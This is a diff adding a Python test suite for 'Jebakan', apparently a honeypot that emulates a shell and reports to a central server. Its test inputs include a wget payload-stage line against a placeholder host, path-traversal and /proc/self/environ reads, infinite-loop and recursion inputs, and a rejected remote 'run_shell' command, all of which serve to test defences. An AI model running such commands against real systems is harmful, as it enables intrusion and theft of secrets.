@@ -1,0 +1,265 @@
+# =============================================================================
+# Jebakan - Python-Based Honeypot System
+# =============================================================================
+#
+# Author: Keith Pachulski
+# Company: Red Cell Security, LLC
+# Email: keith@redcellsecurity.org
+# Website: www.redcellsecurity.org
+#
+# Copyright (c) 2025 Keith Pachulski. All rights reserved.
+#
+# License: This software is licensed under the MIT License.
+#          You are free to use, modify, and distribute this software
+#          in accordance with the terms of the license.
+#
+# Purpose: This module is part of the Jebakan honeypot system, designed to
+#          create convincing decoy systems to attract and detect attackers.
+#          It provides service emulation, attack logging, and threat intelligence
+#          gathering capabilities for cybersecurity research and network protection.
+#
+# DISCLAIMER: This software is provided "as-is," without warranty of any kind,
+#             express or implied, including but not limited to the warranties
+#             of merchantability, fitness for a particular purpose, and non-infringement.
+#             In no event shall the authors or copyright holders be liable for any claim,
+#             damages, or other liability, whether in an action of contract, tort, or otherwise,
+#             arising from, out of, or in connection with the software or the use or other dealings
+#             in the software.
+#
+# =============================================================================
+#!/usr/bin/env python3
+"""
+Standalone tests. Run with the virtual environment's Python:
+
+    ~/.cache/va-pt/venvs/jebakan/bin/python -m unittest discover -s tests -v
+"""
+
+import copy
+import os
+import subprocess
+import sys
+import tempfile
+import threading
+import time
+import unittest
+
+ROOT = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
+sys.path[:0] = [ROOT, os.path.join(ROOT, "tests")]
+
+from core import central, vfs                                          # noqa: E402
+from core.config import DEFAULT_CONFIG, Config, bind_address           # noqa: E402
+from core.events import EventHub                                       # noqa: E402
+from core.fetch import Refused, next_stage, public_ip                  # noqa: E402
+from core.manager import Manager                                       # noqa: E402
+from core.shell import Shell                                           # noqa: E402
+from mock_central import MockCentral                                   # noqa: E402
+
+
+class Sess:
+    """Stands in for a connection."""
+    ip, port, service, id = "198.51.100.9", 4444, "ssh", "0" * 16
+
+    def __init__(self):
+        self.seen = []
+
+        class hub:
+            class fetcher:
+                submit = staticmethod(lambda *a, **k: None)
+        self.hub = hub
+
+    def log(self, event, **k):
+        self.seen.append((event, k))
+
+    def command(self, *a, **k):
+        pass
+
+    def output(self, text):
+        pass
+
+
+def shell():
+    c = copy.deepcopy(DEFAULT_CONFIG)
+    c["deception"]["seed"] = "test"
+    b = vfs.Bait("test")
+    return Shell(Sess(), vfs.build(c, b), c, "root", "high", cwd="/tmp", bait=b)
+
+
+def until(check, seconds=20):
+    end = time.time() + seconds
+    while time.time() < end:
+        if check():
+            return True
+        time.sleep(0.1)
+    return False
+
+
+class ShellMatchesBash(unittest.TestCase):
+    SCRIPTS = [
+        "for i in 1 2 3; do echo n$i; done",
+        "for i in $(seq 1 3); do if [ $i -eq 2 ]; then echo two; elif [ $i = 3 ]; then echo three; else echo other; fi; done",
+        "i=0; while [ $i -lt 4 ]; do i=$((i+1)); [ $i -eq 2 ] && continue; [ $i -eq 4 ] && break; echo $i; done",
+        'x=arm7; case "$x" in x86*) echo intel;; arm*|mips) echo arm;; *) echo no;; esac',
+        'f() { echo "in $1 $#"; return 3; }; f a b; echo $?',
+        'echo a b c | while read x y; do echo "$y-$x"; done',
+        "{ echo a; echo b; } | sort -r | head -1",
+        'g() { for q in "$@"; do echo q$q; done; }; g 1 2 3',
+        "false && echo 5 | cat; echo 6; echo pre; exit 4; echo post",
+        "A=1; sh -c 'A=2; echo $A; exit'; echo $A",
+        "if [ 1 = 1 ]; then\n  echo multi\n  if [ 2 = 3 ]; then echo no; else echo nested; fi\nfi",
+        'V=x; cat <<EOF\n$V 1\nEOF\ncat <<"EOF"\n$V 2\nEOF',
+        "echo \"a;b\" ';' \"c|d\" \"(e)\" # comment ; echo hidden",
+    ]
+
+    def test_same_output(self):
+        for s in self.SCRIPTS:
+            with self.subTest(s):
+                real = subprocess.run(["bash", "-c", s], capture_output=True, text=True, cwd="/tmp").stdout
+                self.assertEqual(shell().batch(s), real)
+
+    def test_unfinished_lines_continue(self):
+        sh = shell()
+        self.assertEqual([sh.run(x) for x in ("for i in 1 2", "do echo $i", "done")], ["", "", "1\n2\n"])
+
+    def test_hostile_input_ends(self):
+        start = time.time()
+        for s in ("while true; do echo x; done", "f() { f; f; }; f", "(" * 500, "if " * 3000, "$(" * 2000, "x=a; for i in $(seq 60); do x=$x$x; done"):
+            shell().batch(s)
+        self.assertLess(time.time() - start, 20)
+
+    def test_never_reads_the_host(self):
+        self.assertIn("web-prod-01", shell().batch("cat ../../../../etc/hostname"))
+        self.assertIn("No such file", shell().batch("cat /proc/self/environ"))
+
+
+class Fetcher(unittest.TestCase):
+    def test_private_addresses_refused(self):
+        for h in ("127.0.0.1", "10.0.0.1", "169.254.169.254", "0.0.0.0", "100.64.0.1", "2130706433", "224.0.0.1"):
+            with self.subTest(h), self.assertRaises(Refused):
+                public_ip(h)
+
+    def test_next_stage(self):
+        self.assertEqual(next_stage(b"H=http://1.2.3.4\nwget $H/a.sh; # http://docs/x\n"), ["http://1.2.3.4/a.sh"])
+
+
+class Settings(unittest.TestCase):
+    def test_interface_name(self):
+        self.assertEqual(bind_address("lo"), "127.0.0.1")
+        self.assertEqual(bind_address("192.0.2.4"), "192.0.2.4")
+        with self.assertRaises(ValueError):
+            bind_address("nope0")
+
+
+class CentralServer(unittest.TestCase):
+    def setUp(self):
+        self.tmp = tempfile.TemporaryDirectory()
+        self.server = MockCentral(interval=5)
+        self.pots = []
+
+    def tearDown(self):
+        for hub, mgr, cen in self.pots:
+            cen.close()
+            mgr.stop_all()
+            hub.close()
+        self.server.http.shutdown()
+        self.tmp.cleanup()
+
+    def honeypot(self, name="a"):
+        base = os.path.join(self.tmp.name, name)
+        cfg = Config(os.path.join(base, "config", "honeypot.json"), base)
+        cfg.data["network"]["bind_ip"] = "127.0.0.1"
+        cfg.data["analytics"]["enabled"] = False
+        for i, s in enumerate(cfg.data["services"].values()):
+            s["enabled"], s["port"] = False, 21000 + os.getpid() % 2000 * 20 + len(self.pots) * 15 + i
+        hub = EventHub(cfg)
+        mgr = Manager(cfg, hub)
+        cen = central.Central(cfg, hub, mgr, "abc1234", os.path.join(base, "data", "central"))
+        self.pots.append((hub, mgr, cen))
+        return cfg, hub, mgr, cen
+
+    def test_life_of_a_connection(self):
+        cfg, hub, mgr, cen = self.honeypot()
+        srv = self.server
+        hub.log_attack("ssh", "192.0.2.7", 1, "before enrollment", kind="command")
+        hub.q.join()
+        cen.enroll(srv.token())
+        pid = cen.id["honeypot_id"]
+        pot = srv.pots[pid]
+        self.assertEqual(os.stat(cen.ids.pem).st_mode & 0o777, 0o600)
+        self.assertTrue(until(lambda: pot["beats"]))
+        self.assertEqual(pot["beats"][0]["version"], "abc1234")
+
+        # events arrive once, in order, without anything from before enrollment
+        for i in range(1200):
+            hub.log_attack("ssh", "192.0.2.7", 1, f"cmd {i}", {"n": i}, kind="command")
+        self.assertTrue(until(lambda: len(pot["events"]) >= 1200))
+        names = [e["event"] for e in pot["events"].values() if e["service"] == "ssh"]
+        self.assertEqual(names, [f"cmd {i}" for i in range(1200)])
+
+        # an outage delays events, it does not lose them
+        srv.down = True
+        hub.log_attack("ssh", "192.0.2.7", 1, "during outage", kind="command")
+        time.sleep(2)
+        srv.down = False
+        self.assertTrue(until(lambda: any(e["event"] == "during outage" for e in pot["events"].values()), 40))
+
+        # configuration: applied whole, or refused whole
+        port = cfg.data["services"]["redis"]["port"]
+        srv.configs[1] = {"version": 1, "services": {"redis": {"enabled": True}}, "sections": {"deception": {"system_info.hostname": "fleet-01"}}}
+        pot["want"] = 1
+        self.assertTrue(until(lambda: "redis" in mgr.active and cen.managed()))
+        self.assertEqual(cfg.data["deception"]["system_info"]["hostname"], "fleet-01")
+        srv.configs[2] = {"version": 2, "services": {"redis": {"port": port + 1}, "ssh": {"banner": "bad"}}}
+        pot["want"] = 2
+        self.assertTrue(until(lambda: pot["beats"][-1]["config"]["state"] == "rejected"))
+        self.assertEqual(cfg.data["services"]["redis"]["port"], port)
+        srv.configs[3] = {"version": 3, "sections": {"web": {"password_hash": "x"}}}
+        pot["want"] = 3
+        self.assertTrue(until(lambda: "web" in pot["beats"][-1]["config"]["error"]))
+
+        # commands: only the listed ones, once, and not after they expire
+        sha = hub.capture(type("S", (Sess,), {"hub": hub})(), b"payload", "x", "test")
+        ids = {n: srv.command(pid, n, a) for n, a in (("upload_capture", {"sha256": sha}), ("stop_service", {"service": "redis"}), ("run_shell", {"cmd": "id"}))}
+        bad = srv.command(pid, "upload_capture", {"sha256": "../../config/honeypot.json"})
+        old = srv.command(pid, "start_service", {"service": "redis"}, expires_in=-5)
+        self.assertTrue(until(lambda: len(pot["results"]) == 5))
+        self.assertEqual({k: pot["results"][v]["status"] for k, v in ids.items()}, {"upload_capture": "done", "stop_service": "done", "run_shell": "failed"})
+        self.assertEqual((pot["results"][bad]["status"], pot["results"][old]["status"]), ("failed", "expired"))
+        self.assertEqual(srv.uploads, {sha: b"payload"})
+        self.assertNotIn("redis", mgr.active)
+
+        # certificate renewal, then revocation
+        before = open(cen.ids.pem).read()
+        pot["renew"] = "2020-01-01T00:00:00Z"
+        self.assertTrue(until(lambda: pot["renewed"] == 1 and open(cen.ids.pem).read() != before))
+        n = len(pot["beats"])
+        self.assertTrue(until(lambda: len(pot["beats"]) > n))
+        pot["revoked"] = True
+        self.assertTrue(until(lambda: cen.status()["revoked"]))
+        cen.unenroll()
+        self.assertFalse(cen.status()["enrolled"] or cen.managed() or os.path.exists(cen.ids.pem))
+
+    def test_enrollment_refusals(self):
+        srv = self.server
+        good = srv.token()
+        *_, a = self.honeypot("a")
+        a.enroll(good)
+        *_, b = self.honeypot("b")
+        for token, why in ((good, "already used"), (srv.token(ttl=-1), "expired"), (srv.token(ca="0" * 64), "intercepted"), ("nonsense", "not a Jebakan"), ("jebakan1.e30", "damaged")):
+            with self.subTest(why), self.assertRaisesRegex(central.CentralError, why):
+                b.enroll(token)
+            self.assertFalse(b.status()["enrolled"])
+        b.enroll(srv.token())
+        *_, c = self.honeypot("c")
+        with self.assertRaisesRegex(central.CentralError, "allows 2 honeypots"):
+            c.enroll(srv.token())
+
+    def test_server_can_disconnect_a_honeypot(self):
+        *_, a = self.honeypot()
+        a.enroll(self.server.token())
+        cid = self.server.command(a.id["honeypot_id"], "unenroll")
+        pot = next(iter(self.server.pots.values()))
+        self.assertTrue(until(lambda: cid in pot["results"] and not a.status()["enrolled"]))
+
+
+if __name__ == "__main__":
+    unittest.main()
